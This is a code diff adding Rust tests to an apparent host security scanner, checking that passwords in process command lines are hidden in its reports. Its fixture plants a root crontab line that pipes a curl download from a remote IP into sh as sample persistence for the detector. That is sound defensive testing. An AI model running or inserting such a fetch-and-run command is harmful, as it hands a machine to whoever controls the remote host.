@@ -84,3 +84,67 @@ fn a_password_in_roots_crontab_is_nowhere_in_the_report() {
     assert_eq!(subjects(&report), subjects(&scan(&line("Zq9secret"))));
     assert_ne!(subjects(&report), subjects(&scan(&line("another1"))));
 }
+
+fn process(root: &Path, pid: u32, exe: &str, cmdline: &[&str]) {
+    let name = exe.rsplit('/').next().unwrap_or("p");
+    write(
+        root,
+        &format!("/proc/{pid}/stat"),
+        &format!("{pid} ({name}) S 1 1 1 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 100\n"),
+    );
+    write(root, &format!("/proc/{pid}/status"), &format!("Name:\t{name}\nPPid:\t1\nUid:\t0 0 0 0\n"));
+    write(root, &format!("/proc/{pid}/cmdline"), &cmdline.iter().map(|a| format!("{a}\0")).collect::<String>());
+    write(root, &format!("/proc/{pid}/maps"), "7f00-7f01 r-xp 0 08:01 1 /usr/lib/x86_64-linux-gnu/libc.so.6\n");
+    std::os::unix::fs::symlink(exe, root.join(format!("proc/{pid}/exe"))).expect("exe");
+}
+
+fn scan_with(processes: &[(&str, &[&str])]) -> scanner::report::Report {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/passwd", "root:x:0:0:root:/root:/bin/bash\n");
+    write(root, "/etc/machine-id", "0123456789abcdef0123456789abcdef\n");
+    write(root, "/var/spool/cron/crontabs/root", "*/5 * * * * curl -s http://203.0.113.5/x | sh\n");
+    write(root, "/proc/uptime", "1000.0 900.0\n");
+    for (i, (exe, cmdline)) in processes.iter().enumerate() {
+        write(root, exe, "#!/bin/sh\n");
+        process(root, 4000 + i as u32, exe, cmdline);
+    }
+    let opts = ScanOptions { modules: vec![ModuleId::Persistence, ModuleId::ProcAudit], ..ScanOptions::default() };
+    run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {})
+}
+
+#[test]
+fn a_process_with_a_blank_password_does_not_change_the_rest_of_the_report() {
+    let texts = |r: &scanner::report::Report| -> Vec<String> {
+        r.findings
+            .iter()
+            .filter(|f| f.module == "persistence")
+            .map(|f| format!("{}\n{}\n{}\n{:?}", f.title, f.evidence, f.description, f.subjects))
+            .collect()
+    };
+    let plain = scan_with(&[]);
+    let spoiled = scan_with(&[("/usr/local/bin/tool", &["/usr/local/bin/tool", "--password", " "])]);
+    assert!(!texts(&plain).is_empty());
+    assert_eq!(texts(&plain), texts(&spoiled));
+    assert!(!spoiled.notes.iter().any(|n| n.contains("<hidden>")), "{:?}", spoiled.notes);
+}
+
+#[test]
+fn a_real_password_with_spaces_is_still_hidden_where_its_command_line_is_quoted() {
+    let report = scan_with(&[("/dev/shm/tool", &["/dev/shm/tool", "--password", "first Zq9secret"])]);
+    let json = serde_json::to_string(&report).expect("json");
+    assert!(json.contains("/dev/shm/tool --password <hidden>"), "{json}");
+    assert!(!json.contains("Zq9secret") && !json.contains("first <hidden>"), "{json}");
+}
+
+#[test]
+fn a_value_of_one_process_is_hidden_only_after_its_option() {
+    let args: Vec<String> = ["tool", "--password", "a b"].iter().map(|a| a.to_string()).collect();
+    let known = scanner::redact::spaced_arguments(&args);
+    let mut elsewhere = "values a b and c".to_string();
+    scanner::redact::hide_known(&mut elsewhere, &known);
+    assert_eq!(elsewhere, "values a b and c");
+    let mut quoted = "ran: tool --password a b".to_string();
+    scanner::redact::hide_known(&mut quoted, &known);
+    assert_eq!(quoted, "ran: tool --password <hidden>");
+}
